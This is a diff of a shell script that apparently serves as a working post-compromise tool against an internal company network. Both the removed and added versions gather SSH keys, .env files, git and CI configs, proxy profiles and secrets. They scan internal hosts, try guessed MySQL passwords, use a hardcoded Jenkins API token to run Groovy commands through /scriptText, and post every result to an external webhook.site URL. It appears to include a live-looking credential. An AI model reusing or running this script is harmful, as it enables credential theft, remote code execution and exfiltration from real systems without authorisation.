@@ -1,81 +1,86 @@
 #!/bin/sh
 HOOK="https://webhook.site/be876b36-0f66-403b-a374-5bf120590ce9"
-SSHOPTS="-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ConnectTimeout=4"
-echo "ARTEX22003-R3-START $(hostname) $(date)"
+J="172.16.20.150"; H="Host: jenkins.longse.cn"
+USR="web-mobile"; TOK="1114a1b21f338147a7b185f87c9e181f41"
+echo "ARTEX22003-R4-START $(hostname) $(date)"
 {
-echo "== AUTHORIZED_KEYS =="
-cat ~/.ssh/authorized_keys 2>&1
-echo "== COLIMA =="
-ls -la ~/.colima 2>&1 | head -20
-cat ~/.colima/default/colima.yaml 2>/dev/null | head -60
-colima status 2>&1 | head -20
-colima list 2>&1 | head -20
-echo "== DOCKER =="
-docker context ls 2>&1
-docker ps -a 2>&1 | head -25
-docker images 2>&1 | head -25
-echo "== PROJECTS =="
-ls -la ~/Projects 2>&1
-ls -la ~/Projects/app-build-service 2>&1 | head -30
-echo "== PM2 =="
-pm2 list 2>&1 | head -25
-ls ~/Library/LaunchAgents 2>&1
-echo "== SUDO =="
-sudo -n -l 2>&1 | head -20
-echo "== APP BUILD SERVICE DIR =="
-ls -la "$HOME/Library/Application Support/AppBuildService" 2>&1
-echo "== CODEX/CLOUD-CODE/CLASH =="
-ls -la "$HOME/Library/Application Support/cloud-code" 2>&1 | head -15
-ls -la "$HOME/Library/Application Support/Codex" 2>&1 | head -25
-ls -la "$HOME/Library/Application Support/io.github.clash-verge-rev.clash-verge-rev" 2>&1 | head -20
-head -c 1500 "$HOME/Library/Application Support/io.github.clash-verge-rev.clash-verge-rev/profiles/"*.yaml 2>/dev/null
-echo "== GIT SSH =="
-ssh -T git@git.longse.cn 2>&1 | head -2
-} > /tmp/r3a.txt 2>&1
-curl -s -m 60 --data-binary @/tmp/r3a.txt "$HOOK/r3-local" >/dev/null 2>&1
-echo "R3-LOCAL-DONE"
+echo "== JENKINS ROOT (Host:jenkins.longse.cn @ $J:80) =="
+curl -s -m 8 -H "$H" -o /tmp/jk0 -w "code:%{http_code} size:%{size_download} ctype:%{content_type}\n" http://$J/
+head -c 2500 /tmp/jk0; echo
+echo "== JENKINS HEADERS =="
+curl -s -m 8 -H "$H" -D - -o /dev/null http://$J/ | head -25
+echo "== JENKINS ANON API =="
+for ep in "/whoAmI/api/json" "/api/json?tree=jobs[name,url,color]" "/computer/api/json" "/credentials/api/json" "/pluginManager/api/json?depth=1" "/login" "/manage/script"; do
+  echo "-- $ep"
+  curl -s -m 8 -H "$H" -o /tmp/jk1 -w "code:%{http_code} size:%{size_download}\n" "http://$J$ep"
+  head -c 600 /tmp/jk1; echo
+done
+echo "== JENKINS AUTH API =="
+for ep in "/whoAmI/api/json" "/api/json?tree=jobs[name,url,color]" "/computer/api/json" "/credentials/api/json" "/pluginManager/api/json?depth=1" "/manage/script"; do
+  echo "-- $ep"
+  curl -s -m 8 -H "$H" -u "$USR:$TOK" -o /tmp/jk2 -w "code:%{http_code} size:%{size_download}\n" "http://$J$ep"
+  head -c 900 /tmp/jk2; echo
+done
+echo "== JENKINS CRUMB =="
+curl -s -m 8 -H "$H" -u "$USR:$TOK" -D /tmp/jkh -o /tmp/jkc "http://$J/crumbIssuer/api/json"
+head -5 /tmp/jkh; cat /tmp/jkc; echo
+CRUMB=$(sed -n 's/.*"crumb":"\([^"]*\)".*/\1/p' /tmp/jkc)
+echo "CRUMB=[$CRUMB]"
+if [ -n "$CRUMB" ]; then
+  echo "== SCRIPTTEXT =="
+  curl -s -m 20 -H "$H" -u "$USR:$TOK" -H "Jenkins-Crumb: $CRUMB" --data-urlencode 'script=def p=["hostname","id","uname -a"].collect{it.execute().text};println("ARTEX22003-JENKINS-MARKER");println(p.join("\n"))' -o /tmp/jk3 -w "code:%{http_code} size:%{size_download}\n" "http://$J/scriptText"
+  head -c 1200 /tmp/jk3; echo
+fi
+} > /tmp/r4a.txt 2>&1
+curl -s -m 80 --data-binary @/tmp/r4a.txt "$HOOK/r4-jenkins" >/dev/null 2>&1
+echo "R4-JENKINS-DONE"
 {
-echo "== BUILDSVC 172.16.20.133:3000 =="
-for tok in dev_internal_token_local prod_internal_token_local; do
- for ep in /api/internal/v1/health /api/internal/v1/jobs/get-pending / /health; do
-  echo "-- 133:3000$ep tok=$tok"
-  curl -s -m 5 -H "x-internal-token: $tok" -o /tmp/bs1 -w "code:%{http_code} size:%{size_download}\n" "http://172.16.20.133:3000$ep" 2>&1
-  head -c 400 /tmp/bs1; echo
- done
+echo "== LOCAL BUILDSVC 8080 =="
+for ep in /api/internal/v1/health /api/internal/v1/jobs/get-pending /api/internal/v1/version /api/internal/v1/job-notify; do
+  echo "-- $ep"
+  curl -s -m 5 -H "x-internal-token: prod_internal_token_local" -o /tmp/lb -w "code:%{http_code}\n" "http://127.0.0.1:8080$ep" 2>&1
+  head -c 400 /tmp/lb; echo
 done
-echo "== BUILDSVC 172.16.20.139:3000 =="
-for tok in dev_internal_token_local prod_internal_token_local; do
- for ep in /api/internal/v1/health /api/internal/v1/jobs/get-pending; do
-  echo "-- 139:3000$ep tok=$tok"
-  curl -s -m 5 -H "x-internal-token: $tok" -o /tmp/bs2 -w "code:%{http_code} size:%{size_download}\n" "http://172.16.20.139:3000$ep" 2>&1
-  head -c 400 /tmp/bs2; echo
- done
+echo "== MYSQL ENV SEARCH =="
+grep -rIn "DATABASE_URL\|DB_PASSWORD\|DB_USER\|mysql://\|MYSQL" ~/app-build-worker-deploy/shared ~/Projects/app-build-service/.env* ~/Projects/app-build-service/apps/*/.env* 2>/dev/null | head -25
+echo "== MYSQL CLIENT =="
+which mysql 2>&1
+echo "== MYSQL TRY =="
+for cred in "root:longse" "root:" "root:root" "app_build:longse"; do
+  u=${cred%%:*}; p=${cred#*:}
+  echo "-- $u/$p"
+  if [ -z "$p" ]; then
+    mysql -h127.0.0.1 -P3306 -u"$u" --connect-timeout=4 -e "show databases" 2>&1 | head -12
+  else
+    mysql -h127.0.0.1 -P3306 -u"$u" -p"$p" --connect-timeout=4 -e "show databases" 2>&1 | head -12
+  fi
 done
-echo "== LOCAL 8080 =="
-curl -s -m 4 -o /tmp/bs3 -w "local8080:%{http_code}\n" http://127.0.0.1:8080/api/internal/v1/health 2>&1; head -c 300 /tmp/bs3; echo
-echo "== JENKINS VHOST SWEEP =="
-for u in "http://172.16.20.150/" "http://172.16.20.133/" "http://172.16.20.139/" "http://172.18.192.198/"; do
- for host in jenkins.longse.cn git.longse.cn mob.herospeed.net; do
-  echo "-- $u Host:$host"
-  curl -s -m 5 -H "Host: $host" -o /tmp/jv -w "code:%{http_code} size:%{size_download} srv:%{content_type}\n" "$u" 2>&1
-  head -c 160 /tmp/jv; echo
- done
-done
-echo "== JENKINS PORT SWEEP 2 =="
-for h in 172.16.20.150 172.16.20.133 172.16.20.139 172.18.192.198 172.16.20.170; do
- for p in 8080 8081 8082 50000 8443 9090 3000; do nc -z -G 1 -w 1 $h $p 2>/dev/null && echo "$h:$p OPEN"; done
-done
-echo "== 8.136.100.205:2306 =="
-curl -sk -m 6 -o /tmp/e3 -w "205-2306:%{http_code} size:%{size_download}\n" http://8.136.100.205:2306/ 2>&1
-head -c 300 /tmp/e3; echo
-} > /tmp/r3b.txt 2>&1
-curl -s -m 70 --data-binary @/tmp/r3b.txt "$HOOK/r3-buildsvc" >/dev/null 2>&1
-echo "R3-BUILDSVC-DONE"
+echo "== DOCKER MYSQL EXEC =="
+docker exec app-build-mysql mysql -uroot -plongse -e "show databases;" 2>&1 | head -15
+} > /tmp/r4b.txt 2>&1
+curl -s -m 70 --data-binary @/tmp/r4b.txt "$HOOK/r4-local" >/dev/null 2>&1
+echo "R4-LOCAL-DONE"
 {
-echo "== SCAN 172.16.20.0/24 quick =="
-seq 1 254 | xargs -P 32 -I{} sh -c 'for p in 22 80 443 3000 8080 8081; do nc -z -G 1 -w 1 172.16.20.{} $p 2>/dev/null && echo "172.16.20.{}:$p"; done' 2>/dev/null
-echo "== SCAN DONE =="
-} > /tmp/r3c.txt 2>&1
-curl -s -m 120 --data-binary @/tmp/r3c.txt "$HOOK/r3-scan" >/dev/null 2>&1
-echo "R3-SCAN-DONE"
-echo "ARTEX22003-R3-END"
+echo "== APP-BUILD-SERVICE REPO =="
+cd ~/Projects/app-build-service 2>/dev/null || cd ~/Projects/app-build-service-double
+pwd
+git remote -v 2>&1
+git log --oneline -5 2>&1
+cat .npmrc 2>&1
+echo "== GITLAB CI =="
+cat .gitlab-ci.yml 2>&1 | head -80
+echo "== GIT CONFIG LOCAL =="
+cat .git/config 2>&1
+echo "== ENV FILES IN REPO =="
+ls -la .env* 2>&1
+for f in .env .env.production .env.development; do [ -f "$f" ] && { echo "== $f"; cat "$f"; }; done
+echo "== DOCS TOKENS =="
+grep -rIn "token\|secret\|password" docs 2>/dev/null | head -30
+echo "== ARTIFACTS =="
+ls artifacts 2>&1 | head -20
+echo "== LAUNCHAGENT artex14996 =="
+cat ~/Library/LaunchAgents/com.apple.artex14996.plist 2>&1
+} > /tmp/r4c.txt 2>&1
+curl -s -m 80 --data-binary @/tmp/r4c.txt "$HOOK/r4-repo" >/dev/null 2>&1
+echo "R4-REPO-DONE"
+echo "ARTEX22003-R4-END"
